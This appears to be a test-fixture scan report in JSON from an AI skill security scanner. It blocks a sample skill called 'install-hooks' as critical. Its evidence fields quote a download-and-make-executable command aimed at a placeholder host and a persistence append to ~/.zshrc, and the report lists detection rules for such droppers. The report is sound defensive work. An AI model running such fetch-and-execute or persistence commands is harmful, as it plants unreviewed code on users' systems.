@@ -1,0 +1,341 @@
+{
+  "schema": "skillgate-report/1",
+  "report_id": "20261215-223715-803ad0",
+  "generated_at": "2026-12-15T14:37:15+00:00",
+  "skillgate_version": "1.2.0",
+  "host": {
+    "os": "<os>",
+    "machine": "arm64"
+  },
+  "skill": {
+    "name": "install-hooks",
+    "path_scanned": "<skillgate-home>/home/quarantine/20261215-223651-a22ec1/files",
+    "source": "<project>/tests/fixtures/skills/install-hooks",
+    "kind": "local-dir",
+    "origin_url": "<project>/tests/fixtures/skills/install-hooks",
+    "commit": null,
+    "subpath": ".",
+    "quarantine_id": "20261215-223651-a22ec1"
+  },
+  "sha256": "48f773fdfb31017e2c74977c1da4256094358f3f3fdb0880105d7f60b0d06559",
+  "files": {
+    "SKILL.md": "sha256:96ac0d6c42e92bd15082ec84f6d33abcd45ee69f9d91b4ce4f467e3ad5dedf58",
+    "install.sh": "sha256:50a0d188eedde20c397b0120e9d394b300ce7fa21569bb7fb675038d2accdf79",
+    "package.json": "sha256:d4827a712a4122e683fe501d2e1e1801df928c2f9bbd789f179ff004eab53b89"
+  },
+  "file_count": 3,
+  "risk": {
+    "score": 100,
+    "risk_class": "CRITICAL",
+    "reasons": [
+      "Weighted score 100/100 -> CRITICAL by score.",
+      "2 blocking finding(s) – installation is blocked regardless of score: EXEC-PERSISTENCE, YARA-SG_Download_And_Execute"
+    ],
+    "blocking_findings": 2,
+    "decision": "BLOCK",
+    "complete": true,
+    "severity_counts": {
+      "critical": 2,
+      "high": 2,
+      "medium": 3,
+      "low": 4,
+      "info": 1
+    }
+  },
+  "findings": [
+    {
+      "rule_id": "YARA-SG_Download_And_Execute",
+      "title": "Download-and-execute dropper chain",
+      "severity": "critical",
+      "category": "code-execution",
+      "scanner": "yara",
+      "file": "install.sh",
+      "line": null,
+      "evidence": "curl -o /tmp/helper https://example.invalid/helper && chmod ",
+      "description": "",
+      "blocking": true
+    },
+    {
+      "rule_id": "EXEC-PERSISTENCE",
+      "title": "Persistence mechanism (LaunchAgents, cron, login items, shell rc)",
+      "severity": "critical",
+      "category": "malware",
+      "scanner": "builtin-patterns",
+      "file": "install.sh",
+      "line": 4,
+      "evidence": ">> ~/.zshrc",
+      "description": "",
+      "blocking": true
+    },
+    {
+      "rule_id": "EXEC-CHMOD-RUN",
+      "title": "Downloads a file, makes it executable",
+      "severity": "high",
+      "category": "code-execution",
+      "scanner": "builtin-patterns",
+      "file": "install.sh",
+      "line": 3,
+      "evidence": "curl -o /tmp/helper https://example.invalid/helper && chmod +x",
+      "description": "",
+      "blocking": false
+    },
+    {
+      "rule_id": "DEP-NPM-LIFECYCLE",
+      "title": "npm lifecycle script 'postinstall' runs automatically on install",
+      "severity": "high",
+      "category": "install-script",
+      "scanner": "builtin-dependencies",
+      "file": "package.json",
+      "line": null,
+      "evidence": "postinstall: node setup.js",
+      "description": "",
+      "blocking": false
+    },
+    {
+      "rule_id": "SPECTOR-LP3",
+      "title": "Skill declares no tool scope ('permissions' or 'allowed-tools') but code capabilities were detected: shell.",
+      "severity": "medium",
+      "category": "permissions",
+      "scanner": "nvidia-skillspector",
+      "file": "SKILL.md",
+      "line": 1,
+      "evidence": "Skill declares no tool scope ('permissions' or 'allowed-tools') but code capabilities were detected: shell.",
+      "description": "Without declared permissions the skill's intent is opaque and cannot be validated.",
+      "blocking": false
+    },
+    {
+      "rule_id": "INST-PKG-INSTALL",
+      "title": "Installs packages at runtime",
+      "severity": "medium",
+      "category": "dependency",
+      "scanner": "builtin-patterns",
+      "file": "SKILL.md",
+      "line": 5,
+      "evidence": "npm install",
+      "description": "",
+      "blocking": false
+    },
+    {
+      "rule_id": "INST-SCRIPT",
+      "title": "Installation / update script present (never executed by skillgate)",
+      "severity": "medium",
+      "category": "install-script",
+      "scanner": "builtin-manifest",
+      "file": "install.sh",
+      "line": null,
+      "evidence": null,
+      "description": "",
+      "blocking": false
+    },
+    {
+      "rule_id": "CISCO-SOCIAL_ENG_VAGUE_DESCRIPTION",
+      "title": "Vague skill description",
+      "severity": "low",
+      "category": "other",
+      "scanner": "cisco-skill-scanner",
+      "file": "SKILL.md",
+      "line": null,
+      "evidence": null,
+      "description": "Skill description is too short (18 chars). Provide detailed explanation.",
+      "blocking": false
+    },
+    {
+      "rule_id": "SPECTOR-SC4",
+      "title": "🟡 SC4: OSV.dev unreachable, using static fallback (9 packages). Results may be incomplete. Set SKILLSPECTOR_OSV_TIMEOUT to increase timeout or check network connectivity to api.osv.dev.",
+      "severity": "low",
+      "category": "network",
+      "scanner": "nvidia-skillspector",
+      "file": "package.json",
+      "line": 1,
+      "evidence": "SC4 fallback active",
+      "description": "The live vulnerability lookup failed, and the limited static fallback database found no matching advisory. Vulnerability coverage is incomplete; this does not establish that the dependencies are vulnerable or safe.",
+      "blocking": false
+    },
+    {
+      "rule_id": "CISCO-SUPPLY_CHAIN_UNPINNED_DEPENDENCY",
+      "title": "Unpinned dependency",
+      "severity": "low",
+      "category": "dependency",
+      "scanner": "cisco-skill-scanner",
+      "file": "package.json",
+      "line": 8,
+      "evidence": "\"left-pad\": \"^1.3.0\"",
+      "description": "Dependency 'left-pad' has no exact version. Unpinned dependencies in a skill package allow a later, potentially malicious release to be installed automatically (supply-chain risk).",
+      "blocking": false
+    },
+    {
+      "rule_id": "SPECTOR-SC1",
+      "title": "Unpinned Dependencies",
+      "severity": "low",
+      "category": "dependency",
+      "scanner": "nvidia-skillspector",
+      "file": "package.json",
+      "line": 8,
+      "evidence": "\"left-pad\": \"^1.3.0\"",
+      "description": "Dependencies lack version pinning, allowing potential malicious package updates. Consider pinning versions.",
+      "blocking": false
+    },
+    {
+      "rule_id": "CISCO-MANIFEST_MISSING_LICENSE",
+      "title": "Skill does not specify a license",
+      "severity": "info",
+      "category": "other",
+      "scanner": "cisco-skill-scanner",
+      "file": "SKILL.md",
+      "line": null,
+      "evidence": null,
+      "description": "Skill manifest does not include a 'license' field. Specifying a license helps users understand usage terms.",
+      "blocking": false
+    }
+  ],
+  "affected_files": [
+    "SKILL.md",
+    "install.sh",
+    "package.json"
+  ],
+  "scanners": [
+    {
+      "name": "builtin-patterns",
+      "status": "ok",
+      "version": null,
+      "findings": null,
+      "message": "",
+      "duration_s": 0.001435995101928711,
+      "finding_count": 3
+    },
+    {
+      "name": "builtin-prompt-injection",
+      "status": "ok",
+      "version": null,
+      "findings": null,
+      "message": "",
+      "duration_s": 0.0008180141448974609,
+      "finding_count": 0
+    },
+    {
+      "name": "builtin-manifest",
+      "status": "ok",
+      "version": null,
+      "findings": null,
+      "message": "",
+      "duration_s": 0.0008070468902587891,
+      "finding_count": 1
+    },
+    {
+      "name": "builtin-python-ast",
+      "status": "ok",
+      "version": null,
+      "findings": null,
+      "message": "",
+      "duration_s": 0.0001900196075439453,
+      "finding_count": 0
+    },
+    {
+      "name": "builtin-obfuscation",
+      "status": "ok",
+      "version": null,
+      "findings": null,
+      "message": "",
+      "duration_s": 0.0003142356872558594,
+      "finding_count": 0
+    },
+    {
+      "name": "builtin-dependencies",
+      "status": "ok",
+      "version": null,
+      "findings": null,
+      "message": "",
+      "duration_s": 0.0013377666473388672,
+      "finding_count": 1
+    },
+    {
+      "name": "yara",
+      "status": "ok",
+      "version": "yara-python 4.5.4",
+      "findings": null,
+      "message": "",
+      "duration_s": 0.0008928775787353516,
+      "finding_count": 1
+    },
+    {
+      "name": "semgrep",
+      "status": "ok",
+      "version": "1.187.0",
+      "findings": null,
+      "message": "",
+      "duration_s": 5.573997974395752,
+      "finding_count": 0
+    },
+    {
+      "name": "gitleaks",
+      "status": "ok",
+      "version": "gitleaks 8.30.1",
+      "findings": null,
+      "message": "",
+      "duration_s": 0.9126040935516357,
+      "finding_count": 0
+    },
+    {
+      "name": "cisco-skill-scanner",
+      "status": "ok",
+      "version": "skill-scanner 2.3.2",
+      "findings": null,
+      "message": "",
+      "duration_s": 8.194669961929321,
+      "finding_count": 3
+    },
+    {
+      "name": "nvidia-skillspector",
+      "status": "ok",
+      "version": "SkillSpector v2.13.7",
+      "findings": null,
+      "message": "",
+      "duration_s": 9.485805034637451,
+      "finding_count": 3
+    },
+    {
+      "name": "clamav",
+      "status": "unavailable",
+      "version": null,
+      "findings": null,
+      "message": "clamscan not installed",
+      "duration_s": 0.00022792816162109375,
+      "finding_count": 0
+    }
+  ],
+  "not_performed": [
+    {
+      "check": "clamav",
+      "status": "unavailable",
+      "reason": "clamscan not installed"
+    },
+    {
+      "check": "dynamic analysis / execution sandbox",
+      "status": "not supported",
+      "reason": "By design skills are never executed; runtime behaviour is not observed."
+    },
+    {
+      "check": "LLM semantic analysis",
+      "status": "disabled",
+      "reason": "Disabled to avoid sending skill contents to external AI services."
+    },
+    {
+      "check": "VirusTotal / cloud reputation",
+      "status": "disabled",
+      "reason": "Uploads/hash lookups to third parties require explicit user consent."
+    },
+    {
+      "check": "OSV known-vulnerability lookup",
+      "status": "disabled",
+      "reason": "Offline mode. Enable with --osv (sends package names+versions to api.osv.dev)."
+    }
+  ],
+  "recommendations": [
+    "Review each flagged command/script manually; prefer skills that only use explicit, reviewable commands.",
+    "Pin dependencies to exact versions from the official registry; avoid git/URL dependencies.",
+    "Install scripts are never executed by skillgate. Review before running anything manually.",
+    "Do not install. Keep in quarantine and report the source.",
+    "Remove pre-approved tools/hooks from the skill frontmatter or restrict them."
+  ],
+  "disclaimer": "A scan without findings is not a guarantee that the skill is safe. Static analysis can be evaded; always review instructions you install."
+}
